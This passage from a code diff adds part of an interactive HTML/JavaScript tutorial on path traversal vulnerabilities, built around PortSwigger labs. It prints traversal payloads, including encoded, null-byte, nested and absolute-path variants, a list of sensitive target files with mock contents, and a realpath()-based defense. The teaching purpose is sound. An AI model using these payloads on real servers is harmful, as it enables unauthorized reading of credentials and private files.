+      </ul>
+    </div>
+    <div class="card card-g">
+      <h3>✅ Key Lessons</h3>
+      <div class="hl-green" style="font-size:13px; line-height:1.8;">
+        ✓ Extension validation alone is insufficient<br>
+        ✓ Null bytes exploit string handling differences<br>
+        ✓ App vs OS logic mismatch = vulnerability<br>
+        ✓ Always reject null bytes in file inputs
+      </div>
+    </div>
+  </div>
+
+  <div class="sec-nav">
+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <button class="btn" onclick="nextSec()">Next: Why Defenses Fail →</button>
+  </div>
+</div>
+
+<!-- ── SEC 13: WHY DEFENSES FAIL ── -->
+<div class="section" id="sec-12">
+  <div class="sec-tag">// SECTION 13</div>
+  <div class="sec-title">Why Defenses Fail</div>
+  <div class="sec-sub">$ common_mistakes → bypassed_easily</div>
+
+  <div class="grid2">
+    <div class="card card-r">
+      <h3>❌ Blocking ../</h3>
+      <div class="hl-red" style="font-size:13px; line-height:1.7;">
+        <strong>What developers do:</strong> Remove or reject <code>../</code><br><br>
+        <strong>Bypass 1:</strong> <code>/etc/passwd</code> (absolute path)<br>
+        <strong>Bypass 2:</strong> <code>..%2F</code> (URL encode the slash)<br>
+        <strong>Bypass 3:</strong> <code>..%252F</code> (double encode)<br>
+        <strong>Bypass 4:</strong> <code>..\</code> (Windows path separator)
+      </div>
+    </div>
+    <div class="card card-r">
+      <h3>❌ Extension Checks</h3>
+      <div class="hl-red" style="font-size:13px; line-height:1.7;">
+        <strong>What developers do:</strong> Check if filename ends with <code>.jpg</code><br><br>
+        <strong>Bypass 1:</strong> <code>../../../../etc/passwd%00.jpg</code><br>
+        <code>%00</code> terminates before extension is read by OS
+      </div>
+    </div>
+    <div class="card card-r">
+      <h3>❌ Prefix Validation Only</h3>
+      <div class="hl-red" style="font-size:13px; line-height:1.7;">
+        <strong>What developers do:</strong> Check path starts with <code>/var/www/images/</code><br><br>
+        <strong>Bypass:</strong> <code>/var/www/images/../../../etc/passwd</code><br>
+        Prefix matches → traversal executes after
+      </div>
+    </div>
+    <div class="card card-r">
+      <h3>❌ Stripping Once</h3>
+      <div class="hl-red" style="font-size:13px; line-height:1.7;">
+        <strong>What developers do:</strong> Remove all <code>../</code> once<br><br>
+        Input: <code>....//....//etc/passwd</code><br>
+        After strip: <code>../../etc/passwd</code><br>
+        The nested sequences survive a single-pass strip!
+      </div>
+    </div>
+  </div>
+
+  <div class="card card-y">
+    <h3>🧠 The Root Problem</h3>
+    <div class="hl-yellow" style="font-size:14px; text-align:center; line-height:1.8;">
+      All these defenses work at the <strong style="color:var(--accent4)">string level</strong>.<br>
+      The file system resolves paths at the <strong style="color:var(--accent2)">OS level</strong>.<br><br>
+      This gap between string validation and OS path resolution is the fundamental vulnerability.
+    </div>
+  </div>
+
+  <div class="sec-nav">
+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <button class="btn" onclick="nextSec()">Next: Defense & Mitigation →</button>
+  </div>
+</div>
+
+<!-- ── SEC 14: DEFENSE ── -->
+<div class="section" id="sec-13">
+  <div class="sec-tag">// SECTION 14</div>
+  <div class="sec-title">Defense & Mitigation</div>
+  <div class="sec-sub">$ realpath() + whitelist = actual_security</div>
+
+  <div class="card">
+    <h3>🛡 Toggle Protection — See the Effect</h3>
+    <div style="display:flex; gap:10px; flex-wrap:wrap; margin-bottom:16px;">
+      <button class="btn btn-g" onclick="toggleDef('realpath')">Toggle realpath()</button>
+      <button class="btn btn-g" onclick="toggleDef('whitelist')">Toggle Whitelist</button>
+      <button class="btn btn-g" onclick="toggleDef('reject-abs')">Toggle Reject Absolute Paths</button>
+      <button class="btn btn-r" onclick="toggleDef('js-strip')">Toggle String Stripping</button>
+    </div>
+    <div id="def-rows">
+      <div class="def-row" id="def-realpath">
+        <div class="def-label">realpath() + base directory comparison</div>
+        <div class="def-status bad" id="ds-realpath">OFF — Traversal works ⚠️</div>
+      </div>
+      <div class="def-row" id="def-whitelist">
+        <div class="def-label">File ID whitelist (no direct filename from user)</div>
+        <div class="def-status bad" id="ds-whitelist">OFF — Direct access possible ⚠️</div>
+      </div>
+      <div class="def-row" id="def-reject-abs">
+        <div class="def-label">Reject absolute paths and null bytes</div>
+        <div class="def-status bad" id="ds-reject-abs">OFF — Absolute bypass works ⚠️</div>
+      </div>
+      <div class="def-row" id="def-js-strip">
+        <div class="def-label">String-based ../ stripping only</div>
+        <div class="def-status bad" id="ds-js-strip">OFF — Easily bypassed ⚠️</div>
+      </div>
+    </div>
+    <div id="def-note" class="hl-yellow" style="margin-top:12px; font-size:12px; font-family:'JetBrains Mono',monospace;">
+      ⟶ Toggle defenses above to understand what actually works
+    </div>
+  </div>
+
+  <div class="grid2">
+    <div class="card card-g">
+      <h3>✅ Effective Defenses</h3>
+      <div class="hl-green" style="margin-bottom:10px; font-size:13px;">
+        <strong style="color:var(--accent3)">1. realpath() Validation</strong><br>
+        <div class="code" style="font-size:11px; margin-top:6px;">
+<span class="var">$base</span> = <span class="str">"/var/www/images/"</span>;<br>
+<span class="var">$real</span> = <span class="fn">realpath</span>(<span class="var">$base</span> . <span class="var">$file</span>);<br>
+<span class="kw">if</span> (!<span class="fn">str_starts_with</span>(<span class="var">$real</span>, <span class="var">$base</span>)) die(<span class="str">"DENIED"</span>);
+        </div>
+      </div>
+      <div class="hl-green" style="font-size:13px;">
+        <strong style="color:var(--accent3)">2. File ID Whitelist</strong><br>
+        User sends an ID → server maps ID to filename<br>
+        User never touches the file path directly.
+      </div>
+    </div>
+    <div class="card card-r">
+      <h3>❌ Ineffective Defenses</h3>
+      <div class="hl-red" style="margin-bottom:10px; font-size:13px;">
+        ✗ Blocking <code>../</code> as a string<br>
+        ✗ Extension checks alone<br>
+        ✗ Prefix-only validation<br>
+        ✗ Client-side validation<br>
+        ✗ Single-pass stripping<br>
+      </div>
+      <div class="hl-yellow" style="font-size:12px;">
+        All string-based defenses operate before OS resolution. The OS always wins.
+      </div>
+    </div>
+  </div>
+
+  <div class="sec-nav">
+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <button class="btn" onclick="nextSec()">Next: Real-World Impact →</button>
+  </div>
+</div>
+
+<!-- ── SEC 15: REAL WORLD IMPACT ── -->
+<div class="section" id="sec-14">
+  <div class="sec-tag">// SECTION 15</div>
+  <div class="sec-title">Real-World Impact</div>
+  <div class="sec-sub">$ what_attackers_do_with_file_access</div>
+
+  <div class="grid3">
+    <div class="impact-item">
+      <div class="impact-icon">🔑</div>
+      <div class="impact-title">Credential Theft</div>
+      <div class="impact-desc">Read /etc/passwd and /etc/shadow to extract password hashes — crack offline.</div>
+      <span class="sev-tag sev-c">CRITICAL</span>
+    </div>
+    <div class="impact-item">
+      <div class="impact-icon">⚙️</div>
+      <div class="impact-title">Config Exposure</div>
+      <div class="impact-desc">Read database credentials from config.php, .env, web.config — full DB access.</div>
+      <span class="sev-tag sev-c">CRITICAL</span>
+    </div>
+    <div class="impact-item">
+      <div class="impact-icon">📜</div>
+      <div class="impact-title">Source Code Leak</div>
+      <div class="impact-desc">Read server-side source code — discover other vulnerabilities and business logic.</div>
+      <span class="sev-tag sev-c">CRITICAL</span>
+    </div>
+    <div class="impact-item">
+      <div class="impact-icon">🔐</div>
+      <div class="impact-title">SSH Key Theft</div>
+      <div class="impact-desc">Read ~/.ssh/id_rsa — gives SSH access to the server without a password.</div>
+      <span class="sev-tag sev-c">CRITICAL</span>
+    </div>
+    <div class="impact-item">
+      <div class="impact-icon">🌐</div>
+      <div class="impact-title">API Key Exposure</div>
+      <div class="impact-desc">Steal cloud provider keys, payment processor tokens, internal service credentials.</div>
+      <span class="sev-tag sev-h">HIGH</span>
+    </div>
+    <div class="impact-item">
+      <div class="impact-icon">🚀</div>
+      <div class="impact-title">RCE Chain</div>
+      <div class="impact-desc">Path traversal → read log files → inject PHP → LFI to execute → full RCE.</div>
+      <span class="sev-tag sev-c">CRITICAL</span>
+    </div>
+  </div>
+
+  <div class="card card-y">
+    <h3>🏆 Notable Real-World Cases</h3>
+    <div class="grid2">
+      <div class="hl-yellow" style="font-size:13px; line-height:1.7;">
+        <strong style="color:var(--accent4)">Palo Alto GlobalProtect (2024)</strong><br>
+        CVE-2024-3400 — Path traversal in VPN appliance allowed unauthenticated command injection.
+      </div>
+      <div class="hl-yellow" style="font-size:13px; line-height:1.7;">
+        <strong style="color:var(--accent4)">Cisco IOS XE (2023)</strong><br>
+        CVE-2023-20198 — Directory traversal enabling privilege escalation on network devices.
+      </div>
+    </div>
+  </div>
+
+  <div style="text-align:center; margin-top:30px; padding:36px; background:var(--card); border:1px solid var(--accent3); border-radius:12px;">
+    <div style="font-size:52px; margin-bottom:12px;">🎓</div>
+    <div style="font-family:'Syne',sans-serif; font-size:24px; font-weight:800; color:var(--accent3); text-shadow:var(--glow3); margin-bottom:8px;">PathEscape Complete</div>
+    <div style="font-size:14px; color:var(--dim); max-width:500px; margin:0 auto 20px;">You now understand path traversal from basic concepts through 5 real PortSwigger labs, bypass techniques, and true defenses.</div>
+    <div class="grid3" style="max-width:500px; margin:0 auto 20px;">
+      <div class="big-stat"><div class="stat-num">5</div><div class="stat-label">Labs Covered</div></div>
+      <div class="big-stat"><div class="stat-num" style="color:var(--accent2)">4</div><div class="stat-label">Bypass Techniques</div></div>
+      <div class="big-stat"><div class="stat-num" style="color:var(--accent3)">∞</div><div class="stat-label">Attacker Logic</div></div>
+    </div>
+    <button class="btn btn-g" onclick="goTo(0)">↺ Restart from Beginning</button>
+  </div>
+
+  <div class="sec-nav">
+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <div></div>
+  </div>
+</div>
+
+</div><!-- /main -->
+
+<script>
+let cur = 0;
+const TOTAL = 15;
+const visited = new Set([0]);
+const defStates = {};
+
+// NAV
+function goTo(n) {
+  document.getElementById('sec-' + cur).classList.remove('active');
+  const navs = document.querySelectorAll('.nav-item');
+  navs[cur].classList.remove('active');
+  visited.add(cur);
+  visited.add(n);
+  cur = n;
+  document.getElementById('sec-' + n).classList.add('active');
+  navs.forEach((el, i) => {
+    el.classList.remove('active', 'done');
+    if (i === n) { el.classList.add('active'); }
+    else if (visited.has(i)) {
+      el.classList.add('done');
+      if (!el.querySelector('.nav-chk')) {
+        const chk = document.createElement('span');
+        chk.className = 'nav-chk'; chk.textContent = '✓';
+        el.appendChild(chk);
+      }
+    }
+  });
+  document.getElementById('main').scrollTop = 0;
+  updateProgress();
+}
+function nextSec() { if (cur < TOTAL - 1) goTo(cur + 1); }
+function prevSec() { if (cur > 0) goTo(cur - 1); }
+
+function updateProgress() {
+  const pct = Math.round((visited.size / TOTAL) * 100);
+  document.getElementById('pf').style.width = pct + '%';
+  document.getElementById('ptxt').textContent = visited.size + ' / ' + TOTAL + ' visited';
+}
+
+// SEC 1 FILE TREE
+const fileData = {
+  images: { name: '/var/www/html/images/', content: '// Directory listing:\ndog.jpg\ncat.jpg\nbanner.png', status: '✓ Allowed — normal application folder', safe: true },
+  dog: { name: '/var/www/html/images/dog.jpg', content: '[Binary image data]\nFormat: JPEG\nSize: 48KB\n\n(Normal — no threat)', status: '✓ Normal image file', safe: true },
+  cat: { name: '/var/www/html/images/cat.jpg', content: '[Binary image data]\nFormat: JPEG\nSize: 32KB\n\n(Normal — no threat)', status: '✓ Normal image file', safe: true },
+  passwd: { name: '/etc/passwd', content: 'root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nwiener:x:1000:1000:Peter:/home/peter:/bin/bash', status: '⚠️ SENSITIVE — user accounts exposed!', safe: false },
+  shadow: { name: '/etc/shadow', content: 'root:$6$BepNL3T8$xyz...hashed...password:19000:0:99999:7:::\nwww-data:*:18858:0:99999:7:::\nwienera:$6$rPqzH...:19200:0:99999:7:::',  status: '🔴 CRITICAL — hashed passwords exposed!', safe: false }
+};
+
+function previewFile(key) {
+  const d = fileData[key];
+  document.getElementById('file-content').textContent = d.content;
+  document.getElementById('file-content').style.color = d.safe ? 'var(--accent3)' : 'var(--accent2)';
+  document.getElementById('file-status').textContent = d.status;
+  document.getElementById('file-status').style.color = d.safe ? 'var(--accent3)' : 'var(--accent2)';
+  const h = document.querySelector('.file-preview-header');
+  h.textContent = '📄 ' + d.name;
+}
+
+// SEC 2 FLOW
+const flowSteps = [
+  { path: '<span class="path-seg traversal">dog.jpg</span>', explain: '① User sends: filename=dog.jpg — appears to be a normal image filename.' },
+  { path: '<span class="path-seg normal">/var/www/images/</span><span class="path-seg traversal">dog.jpg</span>', explain: '② App concatenates: base path + user input = /var/www/images/dog.jpg (no validation).' },
+  { path: '<span class="path-seg normal">/var/www/images/</span><span class="path-seg traversal">../../../</span><span class="path-seg target">etc/passwd</span>', explain: '③ Attacker replaces filename with ../../../etc/passwd — each ../ moves up one directory level.' },
+  { path: '<span class="path-seg target">/etc/passwd</span>', explain: '④ OS resolves the full path: /var/www/images/../../../etc/passwd → simplifies to /etc/passwd' },
+  { path: '<span class="path-seg traversal">root:x:0:0:root:/root:/bin/bash...</span>', explain: '⑤ Server reads the file and returns its contents. The password file is now exposed.' }
+];
+
+function showFlow(n) {
+  document.getElementById('flow-path').innerHTML = flowSteps[n].path;
+  document.getElementById('flow-explain').textContent = flowSteps[n].explain;
+}
+
+// SEC 3 TRAVERSAL SLIDER
+const travLevels = [
+  { dirs: [{ label: '📁 images/', type: 'active-dir', sub: 'start here' }], path: '/var/www/html/images/', explain: 'Starting position: inside the images directory. This is the allowed zone.' },
+  { dirs: [{ label: '📁 images/', type: '' }, { label: '→', type: 'arrow' }, { label: '📁 html/', type: 'active-dir', sub: '../ applied' }], path: '/var/www/<span class="path-seg traversal">../</span>html/', explain: '../ moves up ONE level — from images/ to html/.' },
+  { dirs: [{ label: '📁 images/', type: '' }, { label: '→', type: 'arrow' }, { label: '📁 html/', type: '' }, { label: '→', type: 'arrow' }, { label: '📁 www/', type: 'active-dir', sub: '../../' }], path: '/var/<span class="path-seg traversal">../../</span>www/', explain: '../../ moves up TWO levels — from images/ through html/ to www/.' },
+  { dirs: [{ label: '📁 images/', type: '' }, { label: '→', type: 'arrow' }, { label: '📁 www/', type: '' }, { label: '→', type: 'arrow' }, { label: '📁 var/', type: 'active-dir', sub: '../../../' }], path: '/<span class="path-seg traversal">../../../</span>var/', explain: '../../../ moves up THREE levels — reaching /var.' },
+  { dirs: [{ label: '📁 images/', type: '' }, { label: '→', type: 'arrow' }, { label: '📁 var/', type: '' }, { label: '→', type: 'arrow' }, { label: '📁 / (root)', type: 'active-dir', sub: '../../../../' }], path: '<span class="path-seg traversal">../../../../</span>', explain: '../../../../ moves FOUR levels — reaching the filesystem root /.' },
+  { dirs: [{ label: '📁 / (root)', type: '' }, { label: '→', type: 'arrow' }, { label: '📁 etc/', type: '' }, { label: '→', type: 'arrow' }, { label: '🔴 passwd', type: 'escape', sub: 'TARGET' }], path: '<span class="path-seg traversal">../../../../</span><span class="path-seg target">etc/passwd</span>', explain: '../../../../etc/passwd — traversal complete! We\'ve escaped to /etc/passwd.' }
+];
+
+function updateTraversal(v) {
+  const d = travLevels[v];
+  const wrap = document.getElementById('trav-display');
+  wrap.innerHTML = '';
+  d.dirs.forEach(nd => {
+    if (nd.type === 'arrow') {
+      const a = document.createElement('span'); a.className = 'f-arrow'; a.textContent = '→';
+      wrap.appendChild(a);
+    } else {
+      const node = document.createElement('div');
+      node.className = 'fnode ' + nd.type;
+      node.innerHTML = nd.label + (nd.sub ? `<div style="font-size:10px;color:var(--dim)">${nd.sub}</div>` : '');
+      wrap.appendChild(node);
+    }
+  });
+  document.getElementById('trav-path').innerHTML = d.path;
+  document.getElementById('trav-explain').textContent = d.explain;
+}
+
+// SEC 5 TARGET FILES
+const targetFiles = {
+  passwd: { name: '/etc/passwd', content: 'root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nwiener:x:1000:1000::/home/wiener:/bin/bash', impact: '⚠️ Exposes system users and home directories. Used to enumerate accounts for further attacks.' },
+  shadow: { name: '/etc/shadow', content: 'root:$6$BepNL3T8$abcXYZ...longhashedpassword...:19000:0:99999:7:::\nwiener:$6$rPqzH3...:19200:0:99999:7:::', impact: '🔴 CRITICAL: Contains hashed passwords. Crack offline with hashcat/john to obtain plaintext credentials.' },
+  hostname: { name: '/etc/hostname', content: 'webapp-prod-01.internal.company.com', impact: '🟡 Reveals server hostname — useful for internal network enumeration.' },
+  environ: { name: '/proc/self/environ', content: 'PATH=/usr/local/sbin:/usr/local/bin\nDB_PASSWORD=SuperSecret123!\nAPI_KEY=sk-prod-abc123xyz789\nAPP_ENV=production', impact: '🔴 CRITICAL: May contain database passwords, API keys, secret tokens in environment variables!' },
+  sshkey: { name: '/root/.ssh/id_rsa', content: '-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAA... [truncated]\n-----END OPENSSH PRIVATE KEY-----', impact: '🔴 CRITICAL: SSH private key — gives shell access to the server without password authentication.' },
+  config: { name: '/var/www/html/config.php', content: "<?php\n$db_host = 'localhost';\n$db_user = 'admin';\n$db_pass = 'Pr0dP@ssw0rd!';\n$db_name = 'production_db';\n?>", impact: '🔴 CRITICAL: Database credentials exposed — full read/write access to application database.' },
+  winini: { name: 'C:\\Windows\\win.ini', content: '; for 16-bit app support\n[fonts]\n[extensions]\n[mci extensions]\n[files]', impact: '🟡 Confirms Windows path traversal works. Classic test payload for Windows servers.' },
+  hosts: { name: 'C:\\Windows\\System32\\drivers\\etc\\hosts', content: '127.0.0.1 localhost\n192.168.1.10 db-server.internal\n192.168.1.20 auth-server.internal', impact: '🟡 Reveals internal network hostnames — useful for lateral movement mapping.' },
+  sam: { name: 'C:\\Windows\\System32\\config\\SAM', content: '[Binary SAM database - Windows password hashes]', impact: '🔴 CRITICAL: Windows password hash database — extract and crack with mimikatz/hashcat.' },
+  appsec: { name: 'C:\\inetpub\\wwwroot\\web.config', content: '<connectionStrings>\n  <add name="DB" connectionString="Server=db;Database=prod;User=sa;Password=Admin@123;"/>\n</connectionStrings>', impact: '🔴 CRITICAL: IIS configuration with database connection string and credentials.' }
+};
+
+function showTarget(key) {
+  const d = targetFiles[key];
+  document.getElementById('target-fname').textContent = '📄 ' + d.name;
+  document.getElementById('target-content').textContent = d.content;
+  const imp = document.getElementById('target-impact');
+  imp.style.display = 'block';
+  imp.textContent = d.impact;
+  document.querySelectorAll('.target-file-btn').forEach(b => b.classList.remove('active'));
+  event.currentTarget.classList.add('active');
+}
+
+// SEC 7 PAYLOAD TESTER
+const payloadDB = {
+  'dog.jpg': { success: true, label: '✓ IMAGE LOADED', content: '[JPEG binary data]\nHTTP/200 OK\nContent-Type: image/jpeg', color: 'var(--accent3)', explain: '200 OK — Normal image file served correctly.' },
+  '../../etc/passwd': { success: false, label: '✗ NOT FOUND', content: 'Error: No such file or directory\n/var/www/images/../../etc/passwd', color: 'var(--accent2)', explain: 'Traversal too shallow — 2x ../ doesn\'t escape deep enough. We need 3.' },
+  '../../../etc/passwd': { success: true, label: '⚠️ FILE EXPOSED', content: 'HTTP/200 OK\nContent-Type: text/plain\n\nroot:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nwiener:x:1000:1000::/home/wiener:/bin/bash', color: 'var(--accent2)', explain: '⚠️ ATTACK SUCCESS! 3x ../ escapes to root. /etc/passwd contents returned.' },
+  '../../../../etc/passwd': { success: true, label: '⚠️ FILE EXPOSED', content: 'HTTP/200 OK\n\nroot:x:0:0:root:/root:/bin/bash\nwiener:x:1000:1000::/home/wiener:/bin/bash\n\n(Extra ../ is harmless — still resolves to /etc/passwd)', color: 'var(--accent2)', explain: '⚠️ ATTACK SUCCESS! Extra ../ at root is ignored. Attack still works.' },
+  '/etc/passwd': { success: true, label: '⚠️ ABSOLUTE PATH', content: 'HTTP/200 OK\n\nroot:x:0:0:root:/root:/bin/bash\nwiener:x:1000:1000::/home/wiener:/bin/bash', color: 'var(--accent4)', explain: '⚠️ Absolute path bypass — no ../ needed if absolute paths are not blocked.' },
+  '../../../etc/shadow': { success: true, label: '⚠️ CRITICAL EXPOSED', content: 'HTTP/200 OK\n\nroot:$6$BepNL3T8$abc...:19000\nwiener:$6$rPqzH3...:19200', color: 'var(--accent2)', explain: '🔴 CRITICAL! Shadow file with password hashes exposed. Crack with hashcat.' }
+};
+
+function testPayload(val) {
+  const r = document.getElementById('payload-result');
+  const d = payloadDB[val];
+  if (d) {
+    r.style.border = `1px solid ${d.color}`;
+    r.style.background = `rgba(${d.color === 'var(--accent3)' ? '0,255,136' : d.color === 'var(--accent2)' ? '255,64,96' : '255,170,0'}, 0.06)`;
+    r.innerHTML = `<div style="font-family:'JetBrains Mono',monospace; font-size:11px; color:${d.color}; font-weight:700; margin-bottom:8px;">${d.label}</div><pre style="font-family:'JetBrains Mono',monospace; font-size:11px; color:var(--text); line-height:1.6;">${d.content}</pre><div style="margin-top:10px; font-size:12px; color:var(--dim); font-family:'JetBrains Mono',monospace;">${d.explain}</div>`;
+  } else {
+    r.style.border = '1px solid var(--border)';
+    r.style.background = '#010710';
+    r.innerHTML = `<div style="font-family:'JetBrains Mono',monospace; font-size:12px; color:var(--dim);">Type a known payload or select from buttons above...</div>`;
+  }
+}
+
+function setPayload(v) {
+  document.getElementById('payload-input').value = v;
+  testPayload(v);
+}
+
+// Initial payload test
+testPayload('dog.jpg');
+
+// SEC 10 ENCODING
+const encodeSteps = [
+  { boxes: [{ cls: 'input', v: '../../../etc/passwd' }, { cls: 'step1', v: '../../../etc/passwd' }, { cls: 'step2', v: 'STRIPPED ✗' }], explain: 'Normal payload: ../ detected directly → stripped by the filter. Attack fails.' },
+  { boxes: [{ cls: 'input', v: '..%2F..%2F..%2Fetc%2Fpasswd' }, { cls: 'step1', v: '../../../etc/passwd' }, { cls: 'step2', v: 'STRIPPED ✗' }], explain: 'Single encode: App decodes %2F → / first, then detects ../ → stripped. Still fails.' },
+  { boxes: [{ cls: 'input', v: '..%252F..%252F..%252F' }, { cls: 'step1', v: '..%2F..%2F..%2F' }, { cls: 'step2', v: 'PASSES → /etc/passwd ✓' }], explain: 'Double encode: %252F decodes to %2F. Filter checks for ../ (with actual /) — sees ..%2F (not a slash yet) → passes! OS later resolves %2F as /.' }
+];
+
+function showEncode(n) {
+  const d = encodeSteps[n];
+  const wrap = document.getElementById('encode-display');
+  const boxes = wrap.querySelectorAll('.encode-box');
+  boxes[0].textContent = d.boxes[0].v; boxes[0].className = 'encode-box ' + d.boxes[0].cls;
+  boxes[1].textContent = d.boxes[1].v; boxes[1].className = 'encode-box ' + d.boxes[1].cls;
+  boxes[2].textContent = d.boxes[2].v; boxes[2].className = 'encode-box ' + d.boxes[2].cls;
+  document.getElementById('encode-explain').textContent = d.explain;
+}
+
+// SEC 14 DEFENSE
+const defConfig = {
+  realpath: { off: 'OFF — Traversal works ⚠️', on: 'ON — Traversal resolved and blocked ✓' },
+  whitelist: { off: 'OFF — Direct access possible ⚠️', on: 'ON — Only whitelisted IDs accepted ✓' },
+  'reject-abs': { off: 'OFF — Absolute bypass works ⚠️', on: 'ON — Absolute paths rejected ✓' },
+  'js-strip': { off: 'OFF — Not using string stripping', on: 'ON — String stripping (WEAK — bypassable!) ⚠️' }
+};
+
+function toggleDef(key) {
+  defStates[key] = !defStates[key];
+  const row = document.getElementById('def-' + key);
+  const status = document.getElementById('ds-' + key);
+  const on = defStates[key];
+  const isWeak = key === 'js-strip';
+  if (on) {
+    row.classList.add('protected');
+    status.className = 'def-status ' + (isWeak ? 'bad' : 'ok');
+    status.textContent = defConfig[key].on;
+  } else {
+    row.classList.remove('protected');
+    status.className = 'def-status bad';
+    status.textContent = defConfig[key].off;
+  }
+  const strong = defStates['realpath'] || defStates['whitelist'];
+  const note = document.getElementById('def-note');
+  if (strong) {
+    note.className = 'hl-green'; note.textContent = '✓ Strong server-side defense active — traversal attempts are blocked after path resolution.';
+  } else if (defStates['js-strip']) {
+    note.className = 'hl-red'; note.textContent = '⚠️ String stripping alone is insufficient — double encoding, nested payloads (....//), and absolute paths bypass it.';
+  } else {
+    note.className = 'hl-yellow'; note.textContent = '⟶ Toggle defenses above to understand what actually works';
+  }
+}
+
+updateProgress();
+</script>
+</body>
+</html>
